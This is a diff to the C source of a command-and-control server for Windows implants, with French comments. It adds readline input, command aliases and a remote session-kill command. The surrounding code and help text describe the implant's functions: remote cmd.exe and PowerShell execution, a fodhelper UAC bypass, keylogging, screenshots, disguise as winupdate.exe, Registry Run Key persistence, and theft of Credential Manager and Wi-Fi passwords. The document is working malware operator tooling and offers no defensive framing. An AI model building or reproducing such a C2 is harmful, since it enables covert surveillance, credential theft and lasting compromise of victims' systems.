@@ -13,6 +13,7 @@
  * Commandes du menu principal [C2]> :
  *   sessions / list   — affiche toutes les sessions (actives et mortes)
  *   use <id>          — entre dans le shell interactif d'une session
+ *   kill <id>         — ferme une session à distance
  *   exit / quit       — ferme toutes les sessions et quitte le C2
  *   help              — affiche l'aide
  *
@@ -26,6 +27,11 @@
  *   close             — ferme la session (kill l'implant) et retour au menu
  *   exit              — envoie 'exit' à l'implant (il s'arrête)
  *
+ * Alias courts (session) :
+ *   sc → screenshot, kstart/kstop/kdump → keylog_*,
+ *   mi/mr/ms → masquerade_*, pi/pr/pst → persist_*,
+ *   lc/lw → loot_*, priv → privesc
+ *
  * Protocole implant :
  *   - Les commandes sont envoyées en clair sur le canal TLS.
  *   - Les réponses se terminent par le marqueur "\x00END" (4 octets).
@@ -37,7 +43,7 @@
  *
  * Compilation (Linux / Ubuntu) :
  *   gcc -Wall -Wextra -O2 -o c2_server c2_server.c tls.c \
- *       -lssl -lcrypto -lpthread
+ *       -lssl -lcrypto -lpthread -lreadline
  */
 
 #include "tls.h"
@@ -47,6 +53,8 @@
 #include <unistd.h>
 #include <pthread.h>
 #include <time.h>
+#include <readline/readline.h>
+#include <readline/history.h>
 
 #define BUFFER_SIZE   4096     /* taille max d'une réponse de l'implant   */
 #define MAX_CMD_LEN   1024     /* taille max d'une commande opérateur     */
@@ -54,6 +62,7 @@
 
 /* ========================= Couleurs ANSI ========================= */
 
+/* Couleurs pour printf */
 #define C_RESET   "\033[0m"
 #define C_RED     "\033[1;31m"
 #define C_GREEN   "\033[1;32m"
@@ -61,6 +70,56 @@
 #define C_CYAN    "\033[1;36m"
 #define C_WHITE   "\033[1;37m"
 #define C_DIM     "\033[2m"
+
+/* Couleurs pour readline (wrappées \001..\002 pour le calcul de largeur) */
+#define RL_START  "\001"
+#define RL_END    "\002"
+#define RL_RED    RL_START C_RED RL_END
+#define RL_CYAN   RL_START C_CYAN RL_END
+#define RL_RESET  RL_START C_RESET RL_END
+
+/* ========================= Alias de commandes ========================= */
+
+typedef struct {
+    const char *alias;
+    const char *full;
+} alias_t;
+
+static const alias_t g_aliases[] = {
+    {"sc",     "screenshot"},
+    {"kstart", "keylog_start"},
+    {"kstop",  "keylog_stop"},
+    {"kdump",  "keylog_dump"},
+    {"mi",     "masquerade_install"},
+    {"mr",     "masquerade_remove"},
+    {"ms",     "masquerade_status"},
+    {"pi",     "persist_install"},
+    {"pr",     "persist_remove"},
+    {"pst",    "persist_status"},
+    {"lc",     "loot_creds"},
+    {"lw",     "loot_wifi"},
+    {"priv",   "privesc"},
+    {NULL, NULL}
+};
+
+static void resolve_alias(char *cmd, size_t cmd_size) {
+    char *space = strchr(cmd, ' ');
+    size_t first_len = space ? (size_t)(space - cmd) : strlen(cmd);
+
+    for (const alias_t *a = g_aliases; a->alias; a++) {
+        if (strlen(a->alias) == first_len &&
+            strncmp(cmd, a->alias, first_len) == 0) {
+            char tmp[MAX_CMD_LEN];
+            if (space)
+                snprintf(tmp, sizeof(tmp), "%s%s", a->full, space);
+            else
+                snprintf(tmp, sizeof(tmp), "%s", a->full);
+            strncpy(cmd, tmp, cmd_size - 1);
+            cmd[cmd_size - 1] = '\0';
+            return;
+        }
+    }
+}
 
 /* ========================= Gestion des sessions ========================= */
 
@@ -146,8 +205,9 @@ static void *accept_thread(void *arg) {
         }
         /* Notification dans le terminal (peut interrompre l'affichage du prompt) */
         printf("\n" C_GREEN "[+] Nouvelle session #%d" C_RESET " (%s)\n", id, tls_version(c));
-        printf(C_CYAN "[C2]> " C_RESET);
         fflush(stdout);
+        rl_on_new_line();
+        rl_redisplay();
     }
     return NULL;
 }
@@ -182,22 +242,26 @@ static void interact(session_t *s) {
         printf(" [user]");
     printf("\n" C_DIM "    Tapez 'help' pour la liste des commandes" C_RESET "\n\n");
 
-    for (;;) {
-        if (s->elevated)
-            printf(C_RED "[S%d|admin]> " C_RESET, s->id);
-        else
-            printf(C_CYAN "[S%d|user]> " C_RESET, s->id);
-        fflush(stdout);
+    char prompt[64];
+    if (s->elevated)
+        snprintf(prompt, sizeof(prompt), RL_RED "[S%d|admin]> " RL_RESET, s->id);
+    else
+        snprintf(prompt, sizeof(prompt), RL_CYAN "[S%d|user]> " RL_RESET, s->id);
 
-        if (fgets(cmd, sizeof(cmd), stdin) == NULL)
+    for (;;) {
+        char *line = readline(prompt);
+        if (!line)
             break;
 
-        /* Nettoyage du '\n' final */
-        size_t len = strlen(cmd);
-        if (len > 0 && cmd[len - 1] == '\n')
-            cmd[--len] = '\0';
-        if (len == 0)
+        if (*line == '\0') {
+            free(line);
             continue;
+        }
+        add_history(line);
+
+        strncpy(cmd, line, sizeof(cmd) - 1);
+        cmd[sizeof(cmd) - 1] = '\0';
+        free(line);
 
         /* --- Commandes locales (pas envoyées à l'implant) --- */
 
@@ -209,29 +273,29 @@ static void interact(session_t *s) {
         if (strcmp(cmd, "help") == 0) {
             printf("\n");
             printf(C_YELLOW "  --- Commandes C2 (locales) ---" C_RESET "\n");
-            printf("  " C_WHITE "bg / background" C_RESET "       retour au menu principal\n");
-            printf("  " C_WHITE "close" C_RESET "                 fermer la session (kill implant)\n");
-            printf("  " C_WHITE "help" C_RESET "                  cette aide\n");
+            printf("  " C_WHITE "bg / background" C_RESET "              retour au menu principal\n");
+            printf("  " C_WHITE "close" C_RESET "                        fermer la session (kill implant)\n");
+            printf("  " C_WHITE "help" C_RESET "                         cette aide\n");
             printf("\n");
             printf(C_YELLOW "  --- Commandes implant ---" C_RESET "\n");
-            printf("  " C_WHITE "<commande>" C_RESET "            execution via cmd.exe\n");
-            printf("  " C_WHITE "ps <commande>" C_RESET "         execution via PowerShell\n");
-            printf("  " C_WHITE "sh <commande>" C_RESET "         shell built-in natif (ls, cd, pwd, cat, whoami, sysinfo, ps, netstat, help)\n");
-            printf("  " C_WHITE "elevate" C_RESET "               UAC bypass auto — lance une session admin\n");
-            printf("  " C_WHITE "privesc <exe_path>" C_RESET "    UAC bypass manuel — lance un exe en admin\n");
-            printf("  " C_WHITE "keylog_start" C_RESET "          demarrer le keylogger\n");
-            printf("  " C_WHITE "keylog_stop" C_RESET "           arreter le keylogger\n");
-            printf("  " C_WHITE "keylog_dump" C_RESET "           recuperer les frappes capturees\n");
-            printf("  " C_WHITE "screenshot [path]" C_RESET "     capture d'ecran PNG sur la cible\n");
-            printf("  " C_WHITE "masquerade_install" C_RESET "    copie vers %%APPDATA%%\\winupdate.exe\n");
-            printf("  " C_WHITE "masquerade_remove" C_RESET "     supprime la copie masquee\n");
-            printf("  " C_WHITE "masquerade_status" C_RESET "     etat de la copie masquee\n");
-            printf("  " C_WHITE "persist_install" C_RESET "       installe la persistance (Registry Run Key)\n");
-            printf("  " C_WHITE "persist_remove" C_RESET "        supprime la persistance\n");
-            printf("  " C_WHITE "persist_status" C_RESET "        verifie si la persistance est active\n");
-            printf("  " C_WHITE "loot_creds" C_RESET "            dump Windows Credential Manager\n");
-            printf("  " C_WHITE "loot_wifi" C_RESET "             extraction mots de passe Wi-Fi\n");
-            printf("  " C_WHITE "exit" C_RESET "                  arret definitif de l'implant\n");
+            printf("  " C_WHITE "<commande>" C_RESET "                   execution via cmd.exe\n");
+            printf("  " C_WHITE "ps <commande>" C_RESET "                execution via PowerShell\n");
+            printf("  " C_WHITE "sh <commande>" C_RESET "                shell built-in natif\n");
+            printf("  " C_WHITE "elevate" C_RESET "                      UAC bypass auto — session admin\n");
+            printf("  " C_WHITE "privesc" C_RESET " | " C_DIM "priv" C_RESET " <exe>         UAC bypass manuel\n");
+            printf("  " C_WHITE "keylog_start" C_RESET " | " C_DIM "kstart" C_RESET "        demarrer le keylogger\n");
+            printf("  " C_WHITE "keylog_stop" C_RESET "  | " C_DIM "kstop" C_RESET "         arreter le keylogger\n");
+            printf("  " C_WHITE "keylog_dump" C_RESET "  | " C_DIM "kdump" C_RESET "         recuperer les frappes\n");
+            printf("  " C_WHITE "screenshot" C_RESET "   | " C_DIM "sc" C_RESET " [path]     capture d'ecran PNG\n");
+            printf("  " C_WHITE "masquerade_install" C_RESET " | " C_DIM "mi" C_RESET "      copie vers %%APPDATA%%\\winupdate.exe\n");
+            printf("  " C_WHITE "masquerade_remove" C_RESET "  | " C_DIM "mr" C_RESET "      supprime la copie masquee\n");
+            printf("  " C_WHITE "masquerade_status" C_RESET "  | " C_DIM "ms" C_RESET "      etat de la copie masquee\n");
+            printf("  " C_WHITE "persist_install" C_RESET "    | " C_DIM "pi" C_RESET "      installe la persistance\n");
+            printf("  " C_WHITE "persist_remove" C_RESET "     | " C_DIM "pr" C_RESET "      supprime la persistance\n");
+            printf("  " C_WHITE "persist_status" C_RESET "     | " C_DIM "pst" C_RESET "     verifie la persistance\n");
+            printf("  " C_WHITE "loot_creds" C_RESET "         | " C_DIM "lc" C_RESET "      dump Credential Manager\n");
+            printf("  " C_WHITE "loot_wifi" C_RESET "          | " C_DIM "lw" C_RESET "      extraction mots de passe Wi-Fi\n");
+            printf("  " C_WHITE "exit" C_RESET "                         arret definitif de l'implant\n");
             printf("\n");
             continue;
         }
@@ -251,6 +315,10 @@ static void interact(session_t *s) {
             printf(C_RED "[!] Session morte" C_RESET "\n");
             break;
         }
+
+        /* Résolution des alias avant traitement */
+        resolve_alias(cmd, sizeof(cmd));
+        size_t len = strlen(cmd);
 
         /* elevate : UAC bypass automatique via fodhelper.exe (T1548.002)
          *
@@ -399,17 +467,19 @@ int main(int argc, char *argv[]) {
     /* On arrive ici quand l'opérateur fait 'bg' depuis une session,
      * ou quand une session se ferme (close/exit/déconnexion). */
     for (;;) {
-        printf(C_CYAN "[C2]> " C_RESET);
-        fflush(stdout);
-
-        if (fgets(cmd, sizeof(cmd), stdin) == NULL)
+        char *line = readline(RL_CYAN "[C2]> " RL_RESET);
+        if (!line)
             break;
 
-        size_t len = strlen(cmd);
-        if (len > 0 && cmd[len - 1] == '\n')
-            cmd[--len] = '\0';
-        if (len == 0)
+        if (*line == '\0') {
+            free(line);
             continue;
+        }
+        add_history(line);
+
+        strncpy(cmd, line, sizeof(cmd) - 1);
+        cmd[sizeof(cmd) - 1] = '\0';
+        free(line);
 
         /* sessions : affiche le tableau de toutes les sessions */
         if (strcmp(cmd, "sessions") == 0 || strcmp(cmd, "list") == 0) {
@@ -460,6 +530,34 @@ int main(int argc, char *argv[]) {
             continue;
         }
 
+        /* kill <id> : ferme une session à distance sans y entrer */
+        if (strncmp(cmd, "kill ", 5) == 0) {
+            int id = atoi(cmd + 5);
+            pthread_mutex_lock(&g_lock);
+            if (id < 0 || id >= g_session_count) {
+                printf(C_RED "[!] Session #%d invalide" C_RESET "\n", id);
+                pthread_mutex_unlock(&g_lock);
+                continue;
+            }
+            if (!g_sessions[id].alive) {
+                printf(C_YELLOW "[*] Session #%d déjà morte" C_RESET "\n", id);
+                pthread_mutex_unlock(&g_lock);
+                continue;
+            }
+            session_t *s = &g_sessions[id];
+            if (s->conn) {
+                tls_send(s->conn, "exit", 4);
+                char ack[8];
+                tls_recv(s->conn, ack, sizeof(ack) - 1);
+                tls_close(s->conn);
+            }
+            s->conn  = NULL;
+            s->alive = 0;
+            printf(C_YELLOW "[*] Session #%d fermée" C_RESET "\n", id);
+            pthread_mutex_unlock(&g_lock);
+            continue;
+        }
+
         /* exit/quit : ferme proprement toutes les sessions et quitte */
         if (strcmp(cmd, "exit") == 0 || strcmp(cmd, "quit") == 0) {
             printf(C_YELLOW "[*] Fermeture du C2…" C_RESET "\n");
@@ -481,6 +579,7 @@ int main(int argc, char *argv[]) {
             printf(C_YELLOW "  --- Menu principal ---" C_RESET "\n");
             printf("  " C_WHITE "sessions / list" C_RESET "   lister les sessions\n");
             printf("  " C_WHITE "use <id>" C_RESET "          interagir avec une session\n");
+            printf("  " C_WHITE "kill <id>" C_RESET "         fermer une session a distance\n");
             printf("  " C_WHITE "exit / quit" C_RESET "       quitter le C2\n");
             printf("  " C_WHITE "help" C_RESET "              cette aide\n");
             printf("\n");
@@ -490,6 +589,7 @@ int main(int argc, char *argv[]) {
         printf(C_RED "[!] Commande inconnue." C_RESET " Tapez " C_WHITE "help" C_RESET "\n");
     }
 
+    rl_clear_history();
     tls_cleanup();
     return 0;
 }
